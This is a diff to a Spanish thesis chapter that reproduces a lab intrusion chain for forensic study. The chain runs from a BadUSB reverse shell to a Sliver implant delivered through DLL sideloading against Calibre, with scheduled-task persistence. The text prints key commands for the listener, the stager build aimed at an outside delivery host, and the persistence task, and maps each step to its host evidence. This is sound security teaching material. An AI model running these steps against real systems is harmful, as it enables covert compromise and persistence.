@@ -72,37 +72,6 @@ La reproducción emplea la misma topología descrita en la metodología (Figura~
 
 Con el entorno ya desplegado, los tiempos orientativos por fase son: \textbf{Fase 1} $\approx$ 30\,min (el grueso es la compilación y prueba del \textit{shellcode}), \textbf{Fase 2} $\approx$ 45--60\,min (instalación de Sliver incluida), \textbf{Fase 3} $\approx$ 15\,min.
 
-% =============================================================================
-
-\section{Mapa de la reproducción}
-\label{sec:mapa-reproduccion}
-
-La Tabla~\ref{tab:tabla-maestra} cruza cada paso del procedimiento con el repositorio y fichero que lo materializa, el comando clave, el resultado esperado y la evidencia que lo confirma en la víctima. Sirve de mapa del capítulo y como puente directo entre la ejecución \textit{hands-on} y el análisis forense posterior.
-
-\begin{table}[H]
-    \centering
-    \caption{Tabla maestra de la reproducción: paso $\rightarrow$ repositorio/archivo $\rightarrow$ comando $\rightarrow$ resultado $\rightarrow$ evidencia}
-    \label{tab:tabla-maestra}
-    \renewcommand{\arraystretch}{1.35}
-    \footnotesize
-    \begin{tabularx}{\textwidth}{|p{2.5cm}|p{2.9cm}|L|p{2.6cm}|p{2.4cm}|}
-        \hline
-        \multicolumn{5}{|c|}{\cellcolor{blue!15}\bfseries Mapa paso $\rightarrow$ repo $\rightarrow$ comando $\rightarrow$ resultado $\rightarrow$ evidencia} \\ \hline
-        \textbf{Paso} & \textbf{Repo / archivo} & \textbf{Comando clave} & \textbf{Resultado esperado} & \textbf{Evidencia en víctima} \\ \hline
-        F1.1 Build \textit{reverse shell} & shellcode-toolkit \texttt{shellcodes/} \texttt{reverse\_shell} & \texttt{uv run tools/build.py reverse\_shell} & \texttt{build/x86/ reverse\_shell.exe} & --- (artefacto ofensivo) \\ \hline
-        F1.1 \textit{Listener} & shellcode-toolkit \texttt{tools/} \texttt{reverse\_shell/} \texttt{mini\_c2.py} & \texttt{uv run python tools/reverse\_shell/mini\_c2.py} & \textit{listener} en \texttt{<PUERTO\_RS>} & --- \\ \hline
-        F1.2 \textit{Payload} BadUSB & ATC \texttt{bad-usb/} \texttt{reverse-shell-disk} & (cargar el \textit{script} en el dispositivo \acrshort{hid}) & PowerShell lanzado en la víctima & Sysmon EID~1; PowerShell EID~4104 \\ \hline
-        F1.3 Descarga y ejecución & ATC \texttt{download.ps1} & \texttt{Start-Process -WindowStyle Hidden} & PE del \textit{shellcode} en \texttt{\$env:TEMP} & \$MFT; Sysmon EID~11/1 \\ \hline
-        F1.3 \textit{Reverse shell} & --- & (conexión TCP saliente) & \textit{shell} interactiva en el atacante & Sysmon EID~3; captura de red \\ \hline
-        F2.1 Implante Sliver & consola Sliver & \texttt{generate --format shellcode --http ...} & \texttt{<IMPLANTE>.bin} & --- (artefacto ofensivo) \\ \hline
-        F2.1 \acrshort{cdn} de entrega & dll-hijack-toolkit \texttt{tools/} \texttt{http-server.py} & \texttt{python tools/http-server.py --port <PUERTO\_HTTP>} & \textit{shellcode} servido por HTTP & Capturas Suricata \\ \hline
-        F2.2 \acrshort{dll} proxy/stager & dll-hijack-toolkit \texttt{build.py} + \texttt{stager/} & \texttt{uv run --with pefile python build.py ...} & \texttt{build/} \texttt{calibre-launcher.dll} \texttt{+ .def} & --- (artefacto ofensivo) \\ \hline
-        F2.3 Despliegue del \textit{hijack} & --- & \texttt{robocopy} + \texttt{ren} + \texttt{copy} & \acrshort{dll} maliciosa junto a \texttt{calibre-debug.exe} & \$MFT; Sysmon EID~11 \\ \hline
-        F2.3 Persistencia & --- & \texttt{schtasks /create /tn "CalibreUpdater"} & Tarea programada diaria & TaskScheduler EID~106/200/201 \\ \hline
-        F2.3 Carga reflectiva + \textit{beacon} & --- & (ejecutar \texttt{calibre-debug.exe}) & \textit{beacon} en la consola Sliver & Sysmon EID~7/3; volcado RAM \\ \hline
-        F3 \textit{Assembly} .NET & ATC \texttt{dot-NET/} \texttt{CreateFile} & \texttt{execute-assembly} (Sliver) & \texttt{desktop\_proof.txt} en el escritorio & Sysmon EID~11/7; \$MFT/USN \\ \hline
-    \end{tabularx}
-\end{table}
 
 % =============================================================================
 
@@ -159,7 +128,7 @@ El \textit{script} se escribe en la tarjeta SD del dispositivo (o se compila en 
 \subsection{Conexión, \textit{listener} y captura de la \textit{shell}}
 \label{sec:rep-f1-listener}
 
-Antes de conectar el dispositivo, se deja escuchando el \textit{listener} en la máquina atacante:
+Antes de conectar el dispositivo, se deja escuchando el \textit{listener} en la máquina atacante. Se trata de un mini \acrshort{c2} incluido en el repositorio \texttt{shellcode-toolkit}, en la carpeta \texttt{tools/} (fichero \texttt{tools/reverse\_shell/mini\_c2.py}):
 
 \begin{verbatim}
 uv run python tools/reverse_shell/mini_c2.py   # escucha en 0.0.0.0:<PUERTO_RS>
@@ -198,12 +167,12 @@ python tools/http-server.py --port <PUERTO_HTTP> /ruta/al/dir
 \subsection{Construcción de la \acrshort{dll} maliciosa (Side Loading + Proxying)}
 \label{sec:rep-f2-build}
 
-Se localiza la \acrshort{dll} legítima \texttt{calibre-launcher.dll} en el directorio de instalación de Calibre (\texttt{C:\textbackslash Program Files\textbackslash Calibre2}) y se copia a la carpeta \texttt{input/} del toolkit. El build es un único comando:
+Para construir la \acrshort{dll} proxy es necesario disponer de una copia de la \acrshort{dll} legítima de la que extraer las exportaciones. La forma habitual es instalar la misma versión del ejecutable objetivo (Calibre) en una máquina de prueba de otro laboratorio y, desde su directorio de instalación, llevar esa \acrshort{dll} legítima a la carpeta \texttt{input/} del toolkit. Así se obtiene una copia válida de la \acrshort{dll} para leer sus exportaciones y generar el \texttt{.def} del proxy. El build es un único comando:
 
 \begin{verbatim}
 git clone https://github.com/nyascla/dll-hijack-toolkit.git
 cd dll-hijack-toolkit
-copy C:\Program Files\Calibre2\calibre-launcher.dll input\
+# obtener calibre-launcher.dll y ponerlo en la carpeta input\
 uv run --with pefile python build.py --lhost <IP_CDN> --lport <PUERTO_HTTP> \
     --payload-path /<IMPLANTE>.bin
 \end{verbatim}
